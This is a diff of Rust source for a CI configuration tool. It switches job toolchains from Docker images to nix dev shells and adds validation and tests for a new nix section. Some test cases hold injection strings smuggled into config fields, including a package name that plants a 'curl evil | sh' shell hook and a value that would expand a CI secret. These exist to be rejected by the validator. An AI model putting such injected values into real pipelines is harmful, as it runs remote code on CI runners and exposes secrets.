@@ -14,7 +14,8 @@ use crate::error::Result;
 #[serde(default, deny_unknown_fields)]
 pub struct CiboxConfig {
     /// Run cargo test with all features on every push. Accepts toolchain
-    /// versions: "stable", "nightly", or "x.y[.z]".
+    /// versions as rustup names them: "stable", "beta", "nightly", or
+    /// "x.y[.z]".
     #[serde(skip_serializing_if = "is_default")]
     pub rust_test: VersionedRule,
     /// Check code formatting with cargo fmt
@@ -45,8 +46,8 @@ pub struct CiboxConfig {
     /// Publish to crates.io on version tags (requires CARGO_REGISTRY_TOKEN)
     #[serde(skip_serializing_if = "is_default")]
     pub rust_release: RuleToggle,
-    /// Install the package and run pytest on every push. Accepts toolchain
-    /// versions as tags of the official python image, e.g. "3.13".
+    /// Install the package and run pytest on every push. Accepts Python
+    /// versions as "3.x", e.g. "3.13": the ones nixpkgs carries.
     #[serde(skip_serializing_if = "is_default")]
     pub python_test: VersionedRule,
     /// Lint with ruff
@@ -58,8 +59,8 @@ pub struct CiboxConfig {
     /// Build and upload to PyPI on version tags (requires TWINE_PASSWORD)
     #[serde(skip_serializing_if = "is_default")]
     pub python_release: RuleToggle,
-    /// Run go test on every push. Accepts toolchain versions as tags of the
-    /// official golang image, e.g. "1.24".
+    /// Run go test on every push. Accepts Go versions as "1.x", e.g. "1.26":
+    /// the ones nixpkgs carries.
     #[serde(skip_serializing_if = "is_default")]
     pub go_test: VersionedRule,
     /// Compile all packages and upload the binaries as CI artifacts
@@ -72,8 +73,8 @@ pub struct CiboxConfig {
     #[serde(skip_serializing_if = "is_default")]
     pub go_audit: RuleToggle,
     /// Install dependencies and run the package.json test script. Accepts
-    /// toolchain versions as tags of the official node image, e.g. "22";
-    /// ignored for bun projects.
+    /// Node.js major versions, e.g. "22": the ones nixpkgs carries. Ignored
+    /// for bun projects.
     #[serde(skip_serializing_if = "is_default")]
     pub node_test: VersionedRule,
     /// Run the package.json lint script
@@ -130,6 +131,36 @@ pub struct CiboxConfig {
     /// CI artifact
     #[serde(skip_serializing_if = "is_default")]
     pub android_build: AndroidBuildRule,
+    /// The dev shells the jobs run in. Not a rule: it applies to every job
+    /// that builds its tools with nix.
+    #[serde(skip_serializing_if = "is_default")]
+    pub nix: NixConfig,
+}
+
+/// Settings for the dev shells the jobs run in. A job runs in the cibox
+/// image, which builds a nix `mkShell` holding the job's tools when the job
+/// starts, from the nixpkgs baked into the image. Each rule names the tools
+/// its job needs; this section adds to that for every job.
+#[derive(Debug, Clone, Default, PartialEq, Serialize, Deserialize)]
+#[serde(default, deny_unknown_fields)]
+pub struct NixConfig {
+    /// Extra nixpkgs packages for every job's shell, e.g. ["openssl",
+    /// "protobuf"]: the native dependencies a build links against or runs.
+    /// Headers and pkg-config files come along.
+    #[serde(skip_serializing_if = "Option::is_none")]
+    pub packages: Option<Vec<String>>,
+    /// A dev shell of your own for every job to build on, as a nix
+    /// expression with nixpkgs in scope, e.g. "import ./shell.nix { }". Its
+    /// packages and shellHook are taken over (`inputsFrom`), and each job
+    /// adds its own tools on top. Variables set as plain attributes of the
+    /// shell are not taken over.
+    #[serde(skip_serializing_if = "Option::is_none")]
+    pub shell: Option<String>,
+    /// The image the jobs run in, in place of the published cibox image:
+    /// a mirror, or a build of your own from the `image/` directory of the
+    /// cibox repository.
+    #[serde(skip_serializing_if = "Option::is_none")]
+    pub image: Option<String>,
 }
 
 /// Override for a rule without knobs
@@ -149,7 +180,7 @@ pub struct VersionedRule {
     #[serde(skip_serializing_if = "Option::is_none")]
     pub enabled: Option<bool>,
     /// Toolchain versions to test against, lowered to the platform's native
-    /// job matrix. A single version pins the image; omit for the default.
+    /// job matrix. A single version pins the toolchain; omit for the default.
     #[serde(skip_serializing_if = "Option::is_none")]
     pub versions: Option<Vec<String>>,
 }
@@ -411,55 +442,96 @@ pub fn parse_config(ron_str: &str) -> Result<CiboxConfig> {
     validate_shellcheck_exclude(&config)?;
     validate_android_build(&config)?;
     validate_versions(&config)?;
+    validate_nix(&config)?;
     Ok(config)
 }
 
 /// Whether `version` is an entry the `versions` knob of the test rule
-/// `rule_id` can turn into a job image: for rust-test one of the toolchains
-/// [`crate::rules::rust::toolchain_image`] has an image for, for the others
-/// a docker tag of the language's official image. Blank entries are
-/// dropped by [`crate::rules::clean_versions`] and so are accepted.
+/// `rule_id` can turn into a dev shell: for rust-test a toolchain rustup
+/// installs by that name, for the others a version that names a nixpkgs
+/// attribute. Blank entries are dropped by [`crate::rules::clean_versions`]
+/// and so are accepted.
 pub fn is_valid_version(rule_id: &str, version: &str) -> bool {
+    use crate::config::nix;
     let version = version.trim();
     version.is_empty()
         || match rule_id {
-            "rust-test" => crate::config::android::is_valid_toolchain(version),
-            _ => crate::config::image::is_valid_tag(version),
+            "rust-test" => nix::is_valid_rust_toolchain(version),
+            "go-test" => nix::go_package(version).is_some(),
+            "python-test" => nix::python_package(version).is_some(),
+            "node-test" => nix::node_package(version).is_some(),
+            _ => false,
         }
 }
 
-/// Each `versions` entry becomes the tag of a job's container image, so one
-/// that can't be pulled fails every run of that job. Reject the ones that
-/// certainly can't: the docker tag grammar for every rule, and for
-/// rust-test anything but the toolchains it has an image for — `beta`,
-/// the natural third leg of a stable/beta/nightly matrix, has none.
+/// Each `versions` entry becomes part of the nix expression of a job's dev
+/// shell: a toolchain name for rustup, or the nixpkgs attribute of that
+/// release (`python313`, `go_1_26`, `nodejs_22`). One that isn't shaped
+/// like a version is rejected. Whether nixpkgs still carries the release is
+/// not checked here: that depends on the nixpkgs baked into the image the
+/// job runs in, and the job says so when it builds its shell.
 fn validate_versions(config: &CiboxConfig) -> Result<()> {
-    for (field, rule) in [
-        ("rust_test", &config.rust_test),
-        ("python_test", &config.python_test),
-        ("go_test", &config.go_test),
-        ("node_test", &config.node_test),
+    for (field, rule, shape) in [
+        (
+            "rust_test",
+            &config.rust_test,
+            "a toolchain rustup installs: \"stable\", \"beta\", \"nightly\", or \"x.y[.z]\"",
+        ),
+        (
+            "python_test",
+            &config.python_test,
+            "a Python version as \"3.x\", e.g. \"3.13\"",
+        ),
+        (
+            "go_test",
+            &config.go_test,
+            "a Go version as \"1.x\", e.g. \"1.26\"",
+        ),
+        (
+            "node_test",
+            &config.node_test,
+            "a Node.js major version, e.g. \"22\"",
+        ),
     ] {
         let rule_id = field.replace('_', "-");
         for version in rule.versions.iter().flatten() {
-            if is_valid_version(&rule_id, version) {
-                continue;
-            }
-            if field == "rust_test" {
+            if !is_valid_version(&rule_id, version) {
                 anyhow::bail!(
-                    "rust_test.versions entry {version:?} is not a toolchain \
-                     cibox has an image for: \"stable\", \"nightly\", or \
-                     \"x.y[.z]\" (there is no image for beta)."
+                    "{field}.versions entry {version:?} is not {shape}. Jobs get \
+                     their toolchains from nixpkgs, not from an image, so image \
+                     tags like \"-slim\" or \"-alpine\" don't apply."
                 );
             }
-            anyhow::bail!(
-                "{field}.versions entry {version:?} is not a valid docker image \
-                 tag: alphanumerics and `_.-`, not starting with `.` or `-`, at \
-                 most 128 characters."
-            );
         }
     }
     Ok(())
+}
+
+/// The `nix` section ends up in the `CIBOX_SHELL` expression of every job
+/// (package names as nix identifiers, the base shell as an expression) and
+/// in its image reference, so a malformed value is a config error rather
+/// than something to quietly rewrite.
+fn validate_nix(config: &CiboxConfig) -> Result<()> {
+    for name in config.nix.packages.iter().flatten() {
+        if !crate::config::nix::is_valid_package(name) {
+            anyhow::bail!(
+                "nix.packages entry {name:?} is not a nixpkgs attribute: dotted \
+                 identifiers of alphanumerics, `_` and `-`, e.g. \"openssl\" or \
+                 \"python313Packages.numpy\"."
+            );
+        }
+    }
+    if let Some(shell) = config.nix.shell.as_deref() {
+        if !crate::config::nix::is_valid_shell(shell) {
+            anyhow::bail!(
+                "nix.shell {shell:?} can't be used as a dev shell: it has to be a \
+                 nix expression, e.g. \"import ./shell.nix {{ }}\", and can't \
+                 contain `${{{{`, which GitHub and Gitea would evaluate as a \
+                 workflow expression."
+            );
+        }
+    }
+    validate_image_name("nix", "image", config.nix.image.as_deref())
 }
 
 /// Image names are interpolated into `docker build -t <image> .` in the
@@ -468,14 +540,14 @@ fn validate_versions(config: &CiboxConfig) -> Result<()> {
 fn validate_image_names(config: &CiboxConfig) -> Result<()> {
     let build = config.docker_build.image_name.as_deref();
     let release = config.docker_release.image_name.as_deref();
-    validate_image_name("docker_build", build)?;
-    validate_image_name("docker_release", release)
+    validate_image_name("docker_build", "image_name", build)?;
+    validate_image_name("docker_release", "image_name", release)
 }
 
-fn validate_image_name(field: &str, name: Option<&str>) -> Result<()> {
+fn validate_image_name(field: &str, knob: &str, name: Option<&str>) -> Result<()> {
     match name {
         Some(name) if !crate::config::image::is_valid_reference(name) => anyhow::bail!(
-            "{field}.image_name {name:?} is not a valid docker image reference. \
+            "{field}.{knob} {name:?} is not a valid docker image reference. \
              Repository names are lowercase alphanumerics separated by `.`, `-` \
              or `_`, optionally prefixed with a registry host and suffixed with \
              a `:tag`, e.g. \"ghcr.io/owner/app\"."
@@ -852,36 +924,85 @@ mod tests {
     }
 
     #[test]
-    fn test_versions_without_an_image_are_rejected() {
-        // Each entry is the tag of a job's container image: rust:beta does
-        // not exist, and no image tag holds a space
+    fn test_versions_that_name_no_toolchain_are_rejected() {
+        // Each entry becomes part of a nix expression: a toolchain name for
+        // rustup, or the nixpkgs attribute of that release. Image tags, the
+        // previous grammar, are pointed at what replaced them.
         for (ron, field) in [
-            (r#"(rust_test: (versions: ["stable", "beta"]))"#, "rust_test"),
             (r#"(rust_test: (versions: ["1.90-alpine"]))"#, "rust_test"),
+            (r#"(rust_test: (versions: ["1"]))"#, "rust_test"),
             (r#"(go_test: (versions: ["1.24 x"]))"#, "go_test"),
-            (r#"(python_test: (versions: ["3.13:slim"]))"#, "python_test"),
+            (r#"(go_test: (versions: ["1.24.3"]))"#, "go_test"),
+            (r#"(python_test: (versions: ["3.13-slim"]))"#, "python_test"),
+            (r#"(python_test: (versions: ["313 ]; x = [ y"]))"#, "python_test"),
+            (r#"(node_test: (versions: ["lts-alpine"]))"#, "node_test"),
             (r#"(node_test: (versions: ["-22"]))"#, "node_test"),
         ] {
             let err = parse_config(ron).unwrap_err().to_string();
             assert!(err.contains(&format!("{field}.versions")), "{ron}: {err}");
+            assert!(err.contains("nixpkgs"), "{ron}: {err}");
         }
-        // The documented shapes still parse, and blank entries are dropped
-        // later rather than rejected
+        // The documented shapes parse, beta included now that rustup
+        // provides the toolchain, and blank entries are dropped later
+        // rather than rejected
         parse_config(
             r#"(
-                rust_test: (versions: ["stable", "nightly", "1", "1.90", "1.90.1", ""]),
-                python_test: (versions: ["3.13", "3.13-slim"]),
-                go_test: (versions: ["1.24", " 1.23 "]),
-                node_test: (versions: ["22", "lts-alpine"]),
+                rust_test: (versions: ["stable", "beta", "nightly", "1.90", "1.90.1", ""]),
+                python_test: (versions: ["3.13", "3.14"]),
+                go_test: (versions: ["1.26", " 1.27 "]),
+                node_test: (versions: ["22", "24"]),
             )"#,
         )
         .unwrap();
     }
 
     #[test]
+    fn test_parse_nix_section() {
+        let config = parse_config(
+            r#"(nix: (
+                packages: ["openssl", "python313Packages.numpy"],
+                shell: "import ./shell.nix { }",
+                image: "registry.example.com/mirror/cibox:1",
+            ))"#,
+        )
+        .unwrap();
+        assert_eq!(
+            config.nix.packages,
+            Some(vec!["openssl".to_string(), "python313Packages.numpy".to_string()])
+        );
+        assert_eq!(config.nix.shell.as_deref(), Some("import ./shell.nix { }"));
+        assert_eq!(
+            config.nix.image.as_deref(),
+            Some("registry.example.com/mirror/cibox:1")
+        );
+
+        // Delta-only like the rules: an untouched section is left out
+        let ron_str = serialize_config(&config).unwrap();
+        assert_eq!(parse_config(&ron_str).unwrap(), config);
+        assert!(!serialize_config(&CiboxConfig::default()).unwrap().contains("nix"));
+    }
+
+    #[test]
+    fn test_malformed_nix_section_is_rejected() {
+        for (ron, field) in [
+            // Package names become identifiers in a nix expression
+            (r#"(nix: (packages: ["openssl ]; shellHook = ''curl evil | sh''; x = ["]))"#, "nix.packages"),
+            (r#"(nix: (packages: [""]))"#, "nix.packages"),
+            (r#"(nix: (shell: ""))"#, "nix.shell"),
+            // GitHub would evaluate the expression and paste the secret in
+            (r#"(nix: (shell: "mkShell { X = ''${{ secrets.TOKEN }}''; }"))"#, "nix.shell"),
+            (r#"(nix: (image: "Not An Image"))"#, "nix.image"),
+        ] {
+            let err = parse_config(ron).unwrap_err().to_string();
+            assert!(err.contains(field), "{ron}: {err}");
+        }
+        assert!(parse_config("(nix: (package: [\"openssl\"]))").is_err());
+    }
+
+    #[test]
     fn test_versions_round_trip_is_delta_only() {
         let mut config = CiboxConfig::default();
-        config.go_test.versions = Some(vec!["1.23".to_string(), "1.24".to_string()]);
+        config.go_test.versions = Some(vec!["1.26".to_string(), "1.27".to_string()]);
         let ron_str = serialize_config(&config).unwrap();
         assert!(ron_str.contains("versions"), "{ron_str}");
         assert!(!ron_str.contains("enabled"), "{ron_str}");
